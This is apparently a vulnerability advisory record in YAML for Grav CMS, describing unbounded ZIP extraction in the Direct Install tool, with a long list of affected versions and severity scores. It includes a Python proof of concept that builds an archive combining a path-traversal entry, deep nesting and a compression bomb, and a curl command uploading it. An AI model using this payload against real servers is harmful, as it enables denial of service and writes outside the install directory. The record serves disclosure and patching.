@@ -1,0 +1,445 @@
+advisory_id: GHSA-2vcx-h8p2-9pg9
+datasource_id: github_osv/GHSA-2vcx-h8p2-9pg9
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-2vcx-h8p2-9pg9/GHSA-2vcx-h8p2-9pg9.json
+aliases:
+  - CVE-2026-59193
+summary: |
+  Grav CMS — Improper Handling of Highly Compressed Data in Installer::unZip()
+  ### Summary
+  An authenticated admin.super user can crash Grav or fill the disk by uploading a specially crafted ZIP archive through the Direct Install tool. The method `Installer::unZip()` calls `ZipArchive::extractTo()` without any limit on uncompressed size, entry count, or directory depth, enabling Zip Bomb (CWE-409), stack overflow (CWE-674), and disk/inode exhaustion.
+  ### Details
+  The vulnerability is in `system/src/Grav/Common/GPM/Installer.php:176-208` (`Installer::unZip()`). The `ZipArchive::extractTo()` call at line 184 is not preceded by any validation of the archive contents.
+
+  Missing validation:
+  - ❌ No total uncompressed size check (decompression bomb — CWE-409)
+  - ❌ No entry count check (inode exhaustion)
+  - ❌ No directory nesting depth check (stack overflow in `Folder::doDelete()` — CWE-674)
+
+  The subsequent cleanup call `Folder::delete($destination)` at line 189 recursively deletes every subdirectory without depth limit (`Folder.php:531-547`). A ZIP with thousands of nested directories will cause PHP's maximum nesting level to be exceeded, so the cleanup fails silently and leaves extracted files on disk.
+
+  The existing Zip Slip fix (GHSA-w48r-jppp-rcfw / CVE-2026-42607, commit 5a12f9be8) only checks for `../` in entry paths and does not add any size, count, or depth limits.
+  ### PoC
+  1. Generate the malicious ZIP:
+
+     python3 cve_poc_grav_zip.py:
+  ```python
+  #!/usr/bin/env python3
+  """
+  CVE PoC — Grav CMS Installer::unZip()
+  Zip Bomb + Zip Slip + Deep Nesting
+  ZIP file to attach to the CVE advisory.
+
+  Note: Zip Slip (../) already has CVE-2026-42607. This PoC targets the Zip Bomb (CWE-409)
+  which has NO CVE — extracted size/depth/count have no limits.
+  """
+
+  import zipfile, os, sys
+
+  OUT = "/tmp/cve_poc_grav.zip"
+
+  def build():
+      with zipfile.ZipFile(OUT, 'w', zipfile.ZIP_DEFLATED) as z:
+          # --- Zip Slip: arbitrary write outside target ---
+          z.writestr("../../../tmp/CVE_POC_SLIP", "ZIP SLIP: writes outside target\n")
+
+          # --- Deep nesting: 100 levels → Folder::delete() has no depth limit ---
+          for i in range(100):
+              z.writestr(f"deep/{'x/' * i}.keep", "")
+
+          # --- Compression bomb: 100 identical files = ratio ~ 196:1 ---
+          for i in range(100):
+              z.writestr(f"bomb/{i}.dat", b"A" * 100_000)
+
+      with zipfile.ZipFile(OUT) as z:
+          infos = z.infolist()
+          compressed = os.path.getsize(OUT)
+          uncompressed = sum(e.file_size for e in infos)
+          slip = any(".." in e.filename for e in infos)
+          depths = [e.filename.count('/') for e in infos]
+
+      print("=" * 60)
+      print("CVE PoC — Grav CMS Installer::unZip()")
+      print("Zip Bomb | Zip Slip | Deep Nesting")
+      print("=" * 60)
+      print(f"File           : {OUT}")
+      print(f"ZIP size       : {compressed:,} B ({compressed/1024:.1f} KB)")
+      print(f"Uncompressed   : {uncompressed:,} B ({uncompressed/1024/1024:.1f} MB)")
+      print(f"Ratio          : {uncompressed/compressed:.0f}:1")
+      print(f"Entries        : {len(infos)}")
+      print(f"Max depth      : {max(depths) if depths else 0}")
+      print(f"Zip Slip (../) : {'YES' if slip else 'NO'}")
+      print(f"\nUpload via Grav Admin → /admin/tools/direct-install?task=directInstall")
+      print(f"Result: disk exhaustion + Folder::delete() stack overflow + arbitrary write")
+  if __name__ == "__main__":
+      build()
+  ```
+
+  3. Authenticate as admin.super and retrieve the nonce from /admin
+
+  4. Upload through Direct Install:
+  ```
+     curl -X POST 'https://target/admin/tools/direct-install?task=directInstall' \
+       -H 'Cookie: grav-admin=<SESSION>' \
+       -F 'admin-nonce=<NONCE>' \
+       -F 'uploaded_file=@/tmp/cve_poc_grav.zip'
+  ```
+  Result: server extracts all entries (9.5 MB → 200 files + 100 nesting levels). The cleanup crashes with "Maximum function nesting level reached" due to 100-level deep recursion.
+  ### Impact
+
+  An authenticated administrator (admin.super) can:
+  - Fill the server disk with highly compressed data (196:1 ratio with simple repeating data, up to 10^11:1 with nested ZIP bombs)
+  - Exhaust inodes via thousands of small files
+  - Trigger a PHP stack overflow via deep directory nesting that prevents cleanup, leaving files on disk permanently
+  - Partially or fully deny service to all users (both authenticated and unauthenticated)
+impacted_packages:
+  - purl: pkg:composer/getgrav/grav
+    affected_versions: vers:composer/>=1.0.0|<2.0.0
+    fixed_versions: vers:composer/2.0.0
+    affected_packages:
+      - pkg:composer/getgrav/grav@1.0.0
+      - pkg:composer/getgrav/grav@1.0.1
+      - pkg:composer/getgrav/grav@1.0.2
+      - pkg:composer/getgrav/grav@1.0.3
+      - pkg:composer/getgrav/grav@1.0.4
+      - pkg:composer/getgrav/grav@1.0.5
+      - pkg:composer/getgrav/grav@1.0.6
+      - pkg:composer/getgrav/grav@1.0.7
+      - pkg:composer/getgrav/grav@1.0.8
+      - pkg:composer/getgrav/grav@1.0.9
+      - pkg:composer/getgrav/grav@1.0.10
+      - pkg:composer/getgrav/grav@1.1.0-beta.1
+      - pkg:composer/getgrav/grav@1.1.0-beta.2
+      - pkg:composer/getgrav/grav@1.1.0-beta.3
+      - pkg:composer/getgrav/grav@1.1.0-beta.4
+      - pkg:composer/getgrav/grav@1.1.0-beta.5
+      - pkg:composer/getgrav/grav@1.1.0-rc.1
+      - pkg:composer/getgrav/grav@1.1.0-rc.2
+      - pkg:composer/getgrav/grav@1.1.0-rc.3
+      - pkg:composer/getgrav/grav@1.1.0
+      - pkg:composer/getgrav/grav@1.1.1
+      - pkg:composer/getgrav/grav@1.1.2
+      - pkg:composer/getgrav/grav@1.1.3
+      - pkg:composer/getgrav/grav@1.1.4
+      - pkg:composer/getgrav/grav@1.1.5
+      - pkg:composer/getgrav/grav@1.1.6
+      - pkg:composer/getgrav/grav@1.1.7
+      - pkg:composer/getgrav/grav@1.1.8
+      - pkg:composer/getgrav/grav@1.1.9-rc.1
+      - pkg:composer/getgrav/grav@1.1.9-rc.2
+      - pkg:composer/getgrav/grav@1.1.9-rc.3
+      - pkg:composer/getgrav/grav@1.1.9
+      - pkg:composer/getgrav/grav@1.1.10
+      - pkg:composer/getgrav/grav@1.1.11
+      - pkg:composer/getgrav/grav@1.1.12
+      - pkg:composer/getgrav/grav@1.1.13
+      - pkg:composer/getgrav/grav@1.1.14
+      - pkg:composer/getgrav/grav@1.1.15
+      - pkg:composer/getgrav/grav@1.1.16
+      - pkg:composer/getgrav/grav@1.1.17
+      - pkg:composer/getgrav/grav@1.2.0-rc.1
+      - pkg:composer/getgrav/grav@1.2.0-rc.2
+      - pkg:composer/getgrav/grav@1.2.0-rc.3
+      - pkg:composer/getgrav/grav@1.2.0
+      - pkg:composer/getgrav/grav@1.2.1
+      - pkg:composer/getgrav/grav@1.2.2
+      - pkg:composer/getgrav/grav@1.2.3
+      - pkg:composer/getgrav/grav@1.2.4
+      - pkg:composer/getgrav/grav@1.3.0-rc.1
+      - pkg:composer/getgrav/grav@1.3.0-rc.2
+      - pkg:composer/getgrav/grav@1.3.0-rc.3
+      - pkg:composer/getgrav/grav@1.3.0-rc.4
+      - pkg:composer/getgrav/grav@1.3.0-rc.5
+      - pkg:composer/getgrav/grav@1.3.0
+      - pkg:composer/getgrav/grav@1.3.1
+      - pkg:composer/getgrav/grav@1.3.2
+      - pkg:composer/getgrav/grav@1.3.3
+      - pkg:composer/getgrav/grav@1.3.4
+      - pkg:composer/getgrav/grav@1.3.5
+      - pkg:composer/getgrav/grav@1.3.6
+      - pkg:composer/getgrav/grav@1.3.7
+      - pkg:composer/getgrav/grav@1.3.8
+      - pkg:composer/getgrav/grav@1.3.9
+      - pkg:composer/getgrav/grav@1.3.10
+      - pkg:composer/getgrav/grav@1.4.0-beta.1
+      - pkg:composer/getgrav/grav@1.4.0-beta.2
+      - pkg:composer/getgrav/grav@1.4.0-beta.3
+      - pkg:composer/getgrav/grav@1.4.0-rc.1
+      - pkg:composer/getgrav/grav@1.4.0-rc.2
+      - pkg:composer/getgrav/grav@1.4.0
+      - pkg:composer/getgrav/grav@1.4.1
+      - pkg:composer/getgrav/grav@1.4.2
+      - pkg:composer/getgrav/grav@1.4.3
+      - pkg:composer/getgrav/grav@1.4.4
+      - pkg:composer/getgrav/grav@1.4.5
+      - pkg:composer/getgrav/grav@1.4.6
+      - pkg:composer/getgrav/grav@1.4.7
+      - pkg:composer/getgrav/grav@1.4.8
+      - pkg:composer/getgrav/grav@1.5.0-beta.1
+      - pkg:composer/getgrav/grav@1.5.0-beta.2
+      - pkg:composer/getgrav/grav@1.5.0-rc.1
+      - pkg:composer/getgrav/grav@1.5.0
+      - pkg:composer/getgrav/grav@1.5.1
+      - pkg:composer/getgrav/grav@1.5.2
+      - pkg:composer/getgrav/grav@1.5.3
+      - pkg:composer/getgrav/grav@1.5.4
+      - pkg:composer/getgrav/grav@1.5.5
+      - pkg:composer/getgrav/grav@1.5.6
+      - pkg:composer/getgrav/grav@1.5.7
+      - pkg:composer/getgrav/grav@1.5.8
+      - pkg:composer/getgrav/grav@1.5.9
+      - pkg:composer/getgrav/grav@1.5.10
+      - pkg:composer/getgrav/grav@1.6.0-beta.1
+      - pkg:composer/getgrav/grav@1.6.0-beta.2
+      - pkg:composer/getgrav/grav@1.6.0-beta.3
+      - pkg:composer/getgrav/grav@1.6.0-beta.4
+      - pkg:composer/getgrav/grav@1.6.0-beta.5
+      - pkg:composer/getgrav/grav@1.6.0-beta.6
+      - pkg:composer/getgrav/grav@1.6.0-beta.7
+      - pkg:composer/getgrav/grav@1.6.0-beta.8
+      - pkg:composer/getgrav/grav@1.6.0-rc.1
+      - pkg:composer/getgrav/grav@1.6.0-rc.2
+      - pkg:composer/getgrav/grav@1.6.0-rc.3
+      - pkg:composer/getgrav/grav@1.6.0-rc.4
+      - pkg:composer/getgrav/grav@1.6.0
+      - pkg:composer/getgrav/grav@1.6.1
+      - pkg:composer/getgrav/grav@1.6.2
+      - pkg:composer/getgrav/grav@1.6.3
+      - pkg:composer/getgrav/grav@1.6.4
+      - pkg:composer/getgrav/grav@1.6.5
+      - pkg:composer/getgrav/grav@1.6.6
+      - pkg:composer/getgrav/grav@1.6.7
+      - pkg:composer/getgrav/grav@1.6.8
+      - pkg:composer/getgrav/grav@1.6.9
+      - pkg:composer/getgrav/grav@1.6.10
+      - pkg:composer/getgrav/grav@1.6.11
+      - pkg:composer/getgrav/grav@1.6.12
+      - pkg:composer/getgrav/grav@1.6.13
+      - pkg:composer/getgrav/grav@1.6.14
+      - pkg:composer/getgrav/grav@1.6.15
+      - pkg:composer/getgrav/grav@1.6.16
+      - pkg:composer/getgrav/grav@1.6.17
+      - pkg:composer/getgrav/grav@1.6.18
+      - pkg:composer/getgrav/grav@1.6.19
+      - pkg:composer/getgrav/grav@1.6.20
+      - pkg:composer/getgrav/grav@1.6.21
+      - pkg:composer/getgrav/grav@1.6.22
+      - pkg:composer/getgrav/grav@1.6.23
+      - pkg:composer/getgrav/grav@1.6.24
+      - pkg:composer/getgrav/grav@1.6.25
+      - pkg:composer/getgrav/grav@1.6.26
+      - pkg:composer/getgrav/grav@1.6.27
+      - pkg:composer/getgrav/grav@1.6.28
+      - pkg:composer/getgrav/grav@1.6.29
+      - pkg:composer/getgrav/grav@1.6.30
+      - pkg:composer/getgrav/grav@1.6.31
+      - pkg:composer/getgrav/grav@1.7.0-beta.1
+      - pkg:composer/getgrav/grav@1.7.0-beta.2
+      - pkg:composer/getgrav/grav@1.7.0-beta.3
+      - pkg:composer/getgrav/grav@1.7.0-beta.4
+      - pkg:composer/getgrav/grav@1.7.0-beta.5
+      - pkg:composer/getgrav/grav@1.7.0-beta.6
+      - pkg:composer/getgrav/grav@1.7.0-beta.7
+      - pkg:composer/getgrav/grav@1.7.0-beta.8
+      - pkg:composer/getgrav/grav@1.7.0-beta.9
+      - pkg:composer/getgrav/grav@1.7.0-beta.10
+      - pkg:composer/getgrav/grav@1.7.0-rc.1
+      - pkg:composer/getgrav/grav@1.7.0-rc.2
+      - pkg:composer/getgrav/grav@1.7.0-rc.3
+      - pkg:composer/getgrav/grav@1.7.0-rc.4
+      - pkg:composer/getgrav/grav@1.7.0-rc.5
+      - pkg:composer/getgrav/grav@1.7.0-rc.6
+      - pkg:composer/getgrav/grav@1.7.0-rc.7
+      - pkg:composer/getgrav/grav@1.7.0-rc.8
+      - pkg:composer/getgrav/grav@1.7.0-rc.9
+      - pkg:composer/getgrav/grav@1.7.0-rc.10
+      - pkg:composer/getgrav/grav@1.7.0-rc.11
+      - pkg:composer/getgrav/grav@1.7.0-rc.12
+      - pkg:composer/getgrav/grav@1.7.0-rc.13
+      - pkg:composer/getgrav/grav@1.7.0-rc.14
+      - pkg:composer/getgrav/grav@1.7.0-rc.15
+      - pkg:composer/getgrav/grav@1.7.0-rc.16
+      - pkg:composer/getgrav/grav@1.7.0-rc.17
+      - pkg:composer/getgrav/grav@1.7.0-rc.18
+      - pkg:composer/getgrav/grav@1.7.0-rc.19
+      - pkg:composer/getgrav/grav@1.7.0-rc.20
+      - pkg:composer/getgrav/grav@1.7.0
+      - pkg:composer/getgrav/grav@1.7.1
+      - pkg:composer/getgrav/grav@1.7.3
+      - pkg:composer/getgrav/grav@1.7.4
+      - pkg:composer/getgrav/grav@1.7.5
+      - pkg:composer/getgrav/grav@1.7.6
+      - pkg:composer/getgrav/grav@1.7.7
+      - pkg:composer/getgrav/grav@1.7.8
+      - pkg:composer/getgrav/grav@1.7.9
+      - pkg:composer/getgrav/grav@1.7.10
+      - pkg:composer/getgrav/grav@1.7.12
+      - pkg:composer/getgrav/grav@1.7.13
+      - pkg:composer/getgrav/grav@1.7.14
+      - pkg:composer/getgrav/grav@1.7.15
+      - pkg:composer/getgrav/grav@1.7.16
+      - pkg:composer/getgrav/grav@1.7.17
+      - pkg:composer/getgrav/grav@1.7.18
+      - pkg:composer/getgrav/grav@1.7.19
+      - pkg:composer/getgrav/grav@1.7.20
+      - pkg:composer/getgrav/grav@1.7.21
+      - pkg:composer/getgrav/grav@1.7.22
+      - pkg:composer/getgrav/grav@1.7.23
+      - pkg:composer/getgrav/grav@1.7.24
+      - pkg:composer/getgrav/grav@1.7.25
+      - pkg:composer/getgrav/grav@1.7.26
+      - pkg:composer/getgrav/grav@1.7.26%2B1
+      - pkg:composer/getgrav/grav@1.7.27
+      - pkg:composer/getgrav/grav@1.7.27%2B1
+      - pkg:composer/getgrav/grav@1.7.28
+      - pkg:composer/getgrav/grav@1.7.29
+      - pkg:composer/getgrav/grav@1.7.29%2B1
+      - pkg:composer/getgrav/grav@1.7.30
+      - pkg:composer/getgrav/grav@1.7.31
+      - pkg:composer/getgrav/grav@1.7.32
+      - pkg:composer/getgrav/grav@1.7.33
+      - pkg:composer/getgrav/grav@1.7.34
+      - pkg:composer/getgrav/grav@1.7.35
+      - pkg:composer/getgrav/grav@1.7.36
+      - pkg:composer/getgrav/grav@1.7.37
+      - pkg:composer/getgrav/grav@1.7.37%2B1
+      - pkg:composer/getgrav/grav@1.7.38
+      - pkg:composer/getgrav/grav@1.7.39
+      - pkg:composer/getgrav/grav@1.7.39%2B1
+      - pkg:composer/getgrav/grav@1.7.39%2B2
+      - pkg:composer/getgrav/grav@1.7.39%2B3
+      - pkg:composer/getgrav/grav@1.7.39%2B4
+      - pkg:composer/getgrav/grav@1.7.40
+      - pkg:composer/getgrav/grav@1.7.41
+      - pkg:composer/getgrav/grav@1.7.41%2B1
+      - pkg:composer/getgrav/grav@1.7.41%2B2
+      - pkg:composer/getgrav/grav@1.7.42
+      - pkg:composer/getgrav/grav@1.7.42%2B1
+      - pkg:composer/getgrav/grav@1.7.42%2B2
+      - pkg:composer/getgrav/grav@1.7.42%2B3
+      - pkg:composer/getgrav/grav@1.7.43
+      - pkg:composer/getgrav/grav@1.7.44
+      - pkg:composer/getgrav/grav@1.7.45
+      - pkg:composer/getgrav/grav@1.7.46
+      - pkg:composer/getgrav/grav@1.7.47
+      - pkg:composer/getgrav/grav@1.7.48
+      - pkg:composer/getgrav/grav@1.7.49
+      - pkg:composer/getgrav/grav@1.7.49%2B1
+      - pkg:composer/getgrav/grav@1.7.49%2B2
+      - pkg:composer/getgrav/grav@1.7.49%2B3
+      - pkg:composer/getgrav/grav@1.7.49%2B4
+      - pkg:composer/getgrav/grav@1.7.49%2B5
+      - pkg:composer/getgrav/grav@1.7.51
+      - pkg:composer/getgrav/grav@1.7.52
+      - pkg:composer/getgrav/grav@1.7.53
+      - pkg:composer/getgrav/grav@1.7.53%2B1
+      - pkg:composer/getgrav/grav@1.7.53%2B10
+      - pkg:composer/getgrav/grav@1.7.53%2B11
+      - pkg:composer/getgrav/grav@1.7.53%2B12
+      - pkg:composer/getgrav/grav@1.7.53%2B2
+      - pkg:composer/getgrav/grav@1.7.53%2B3
+      - pkg:composer/getgrav/grav@1.7.53%2B4
+      - pkg:composer/getgrav/grav@1.7.53%2B5
+      - pkg:composer/getgrav/grav@1.7.53%2B6
+      - pkg:composer/getgrav/grav@1.7.53%2B7
+      - pkg:composer/getgrav/grav@1.7.53%2B8
+      - pkg:composer/getgrav/grav@1.7.53%2B9
+      - pkg:composer/getgrav/grav@1.8.0-beta.1
+      - pkg:composer/getgrav/grav@1.8.0-beta.2
+      - pkg:composer/getgrav/grav@1.8.0-beta.3
+      - pkg:composer/getgrav/grav@1.8.0-beta.4
+      - pkg:composer/getgrav/grav@1.8.0-beta.5
+      - pkg:composer/getgrav/grav@1.8.0-beta.6
+      - pkg:composer/getgrav/grav@1.8.0-beta.7
+      - pkg:composer/getgrav/grav@1.8.0-beta.8
+      - pkg:composer/getgrav/grav@1.8.0-beta.9
+      - pkg:composer/getgrav/grav@1.8.0-beta.10
+      - pkg:composer/getgrav/grav@1.8.0-beta.11
+      - pkg:composer/getgrav/grav@1.8.0-beta.12
+      - pkg:composer/getgrav/grav@1.8.0-beta.13
+      - pkg:composer/getgrav/grav@1.8.0-beta.14
+      - pkg:composer/getgrav/grav@1.8.0-beta.15
+      - pkg:composer/getgrav/grav@1.8.0-beta.16
+      - pkg:composer/getgrav/grav@1.8.0-beta.17
+      - pkg:composer/getgrav/grav@1.8.0-beta.18
+      - pkg:composer/getgrav/grav@1.8.0-beta.19
+      - pkg:composer/getgrav/grav@1.8.0-beta.20
+      - pkg:composer/getgrav/grav@1.8.0-beta.21
+      - pkg:composer/getgrav/grav@1.8.0-beta.22
+      - pkg:composer/getgrav/grav@1.8.0-beta.23
+      - pkg:composer/getgrav/grav@1.8.0-beta.24
+      - pkg:composer/getgrav/grav@1.8.0-beta.25
+      - pkg:composer/getgrav/grav@1.8.0-beta.26
+      - pkg:composer/getgrav/grav@1.8.0-beta.27
+      - pkg:composer/getgrav/grav@1.8.0-beta.28
+      - pkg:composer/getgrav/grav@1.8.0-beta.29
+      - pkg:composer/getgrav/grav@2.0.0-beta.1
+      - pkg:composer/getgrav/grav@2.0.0-beta.2
+      - pkg:composer/getgrav/grav@2.0.0-beta.3
+      - pkg:composer/getgrav/grav@2.0.0-beta.4
+      - pkg:composer/getgrav/grav@2.0.0-rc.1
+      - pkg:composer/getgrav/grav@2.0.0-rc.2
+      - pkg:composer/getgrav/grav@2.0.0-rc.3
+      - pkg:composer/getgrav/grav@2.0.0-rc.4
+      - pkg:composer/getgrav/grav@2.0.0-rc.5
+      - pkg:composer/getgrav/grav@2.0.0-rc.6
+      - pkg:composer/getgrav/grav@2.0.0-rc.7
+      - pkg:composer/getgrav/grav@2.0.0-rc.8
+      - pkg:composer/getgrav/grav@2.0.0-rc.9
+      - pkg:composer/getgrav/grav@2.0.0-rc.10
+    fixed_packages:
+      - pkg:composer/getgrav/grav@2.0.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/getgrav/grav
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/getgrav/grav
+        commit: 23d6f2adf4ce11889c088ac8557c8314baeef781
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '4.9'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:U/C:N/I:N/A:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-2vcx-h8p2-9pg9/GHSA-2vcx-h8p2-9pg9.json
+  - score: '6.9'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:N/AC:L/AT:N/PR:H/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-2vcx-h8p2-9pg9/GHSA-2vcx-h8p2-9pg9.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-409
+references:
+  - url: https://github.com/getgrav/grav
+    reference_type:
+    reference_id:
+  - url: https://github.com/getgrav/grav/releases/tag/2.0.0
+    reference_type: other
+    reference_id: 2.0.0
+  - url: https://github.com/getgrav/grav/commit/23d6f2adf4ce11889c088ac8557c8314baeef781
+    reference_type: other
+    reference_id: 23d6f2adf4ce11889c088ac8557c8314baeef781
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-59193
+    reference_type:
+    reference_id: CVE-2026-59193
+  - url: https://github.com/getgrav/grav/security/advisories/GHSA-2vcx-h8p2-9pg9
+    reference_type: other
+    reference_id: GHSA-2vcx-h8p2-9pg9
+exploits: []
+status: Published
+date_published: '2026-09-16 22:12:10+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '6.2'
+  risk_score: '3.1'
